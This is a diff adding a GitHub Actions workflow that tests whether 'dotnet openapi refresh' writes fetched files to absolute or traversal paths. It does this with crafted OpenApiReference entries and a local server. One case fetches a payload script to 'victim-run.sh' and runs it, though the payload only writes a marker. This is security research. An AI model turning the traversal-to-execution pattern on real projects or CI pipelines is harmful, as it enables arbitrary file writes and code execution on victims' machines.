@@ -1,0 +1,142 @@
+name: v5-h027-r3-probe
+run-name: v5-h027-r3 probe (inert)
+on:
+  push:
+    paths:
+      - '.github/workflows/v5-h027-r3-probe.yml'
+  workflow_dispatch:
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    env:
+      DOTNET_CLI_TELEMETRY_OPTOUT: "1"
+      DOTNET_NOLOGO: "1"
+      DOTNET_SKIP_FIRST_TIME_EXPERIENCE: "1"
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+      - uses: actions/setup-dotnet@v4
+        with:
+          dotnet-version: '11.0.101'
+      - name: install synthetic tool
+        shell: bash
+        run: |
+          set -euo pipefail
+          dotnet --version
+          dotnet tool install --global Microsoft.dotnet-openapi --version 11.0.1
+          export PATH="$HOME/.dotnet/tools:$PATH"
+          dotnet openapi --help || true
+      - name: synthetic refresh probe
+        shell: bash
+        run: |
+          set -euo pipefail
+          export PATH="$HOME/.dotnet/tools:$PATH"
+          root=/tmp/v5h027-r3
+          rm -rf "$root"
+          mkdir -p "$root/www"
+          printf 'V5H027-R3-SENTINEL-ABS' > "$root/www/openapi.json"
+          printf '#!/bin/bash\necho V5H027-R3-EXEC > /tmp/v5h027-r3/exec-marker\n' > "$root/www/payload.sh"
+          (cd "$root/www" && python3 -m http.server 58321 --bind 127.0.0.1 >"$root/http.log" 2>&1 & echo $! > "$root/http.pid")
+          sleep 1
+          url=http://127.0.0.1:58321/openapi.json
+          purl=http://127.0.0.1:58321/payload.sh
+          mkdir -p "$root/proj-abs" "$root/proj-rel" "$root/proj-traverse" "$root/proj-neg" "$root/proj-exec"
+          cat > "$root/proj-abs/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="/tmp/v5h027-r3/out-abs.txt" SourceUrl="http://127.0.0.1:58321/openapi.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-rel/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="openapi.json" SourceUrl="http://127.0.0.1:58321/openapi.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-traverse/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="../out-traverse.txt" SourceUrl="http://127.0.0.1:58321/openapi.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-neg/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="/tmp/v5h027-r3/out-neg.txt" SourceUrl="http://127.0.0.1:58321/other.json" />
+            </ItemGroup>
+          </Project>
+          EOF
+          cat > "$root/proj-exec/App.csproj" <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk">
+            <PropertyGroup>
+              <TargetFramework>net11.0</TargetFramework>
+            </PropertyGroup>
+            <ItemGroup>
+              <OpenApiReference Include="/tmp/v5h027-r3/victim-run.sh" SourceUrl="http://127.0.0.1:58321/payload.sh" />
+            </ItemGroup>
+          </Project>
+          EOF
+          echo '=== ABS ==='
+          set +e
+          (cd "$root/proj-abs" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/abs.log" 2>&1
+          rc_abs=$?
+          set -e
+          echo "RC_ABS=$rc_abs"
+          sed -n '1,30p' "$root/abs.log"
+          test -f "$root/out-abs.txt" && { echo 'ABS_EXISTS'; cat "$root/out-abs.txt"; echo; } || echo 'ABS_ABSENT'
+          echo '=== REL ==='
+          set +e
+          (cd "$root/proj-rel" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/rel.log" 2>&1
+          rc_rel=$?
+          set -e
+          echo "RC_REL=$rc_rel"
+          sed -n '1,30p' "$root/rel.log"
+          test -f "$root/proj-rel/openapi.json" && { echo 'REL_EXISTS'; cat "$root/proj-rel/openapi.json"; echo; } || echo 'REL_ABSENT'
+          echo '=== TRAVERSE ==='
+          set +e
+          (cd "$root/proj-traverse" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/traverse.log" 2>&1
+          rc_traverse=$?
+          set -e
+          echo "RC_TRAVERSE=$rc_traverse"
+          sed -n '1,30p' "$root/traverse.log"
+          test -f "$root/out-traverse.txt" && { echo 'TRAVERSE_EXISTS'; cat "$root/out-traverse.txt"; echo; } || echo 'TRAVERSE_ABSENT'
+          echo '=== NEG ==='
+          set +e
+          (cd "$root/proj-neg" && dotnet openapi refresh --updateProject App.csproj "$url") > "$root/neg.log" 2>&1
+          rc_neg=$?
+          set -e
+          echo "RC_NEG=$rc_neg"
+          sed -n '1,30p' "$root/neg.log"
+          test -f "$root/out-neg.txt" && { echo 'NEG_EXISTS'; cat "$root/out-neg.txt"; echo; } || echo 'NEG_ABSENT'
+          echo '=== EXEC ==='
+          set +e
+          (cd "$root/proj-exec" && dotnet openapi refresh --updateProject App.csproj "$purl") > "$root/exec.log" 2>&1
+          rc_exec=$?
+          set -e
+          echo "RC_EXEC=$rc_exec"
+          sed -n '1,30p' "$root/exec.log"
+          test -f "$root/victim-run.sh" && { echo 'EXEC_FILE_EXISTS'; cat "$root/victim-run.sh"; echo; } || echo 'EXEC_FILE_ABSENT'
+          if test -f "$root/victim-run.sh"; then bash "$root/victim-run.sh"; fi
+          test -f "$root/exec-marker" && { echo 'EXEC_MARKER_EXISTS'; cat "$root/exec-marker"; echo; } || echo 'EXEC_MARKER_ABSENT'
+          echo '=== FILES ==='
+          find "$root" -maxdepth 2 -type f -printf '%p %s\n' | sort
+          kill "$(cat "$root/http.pid")" 2>/dev/null || true
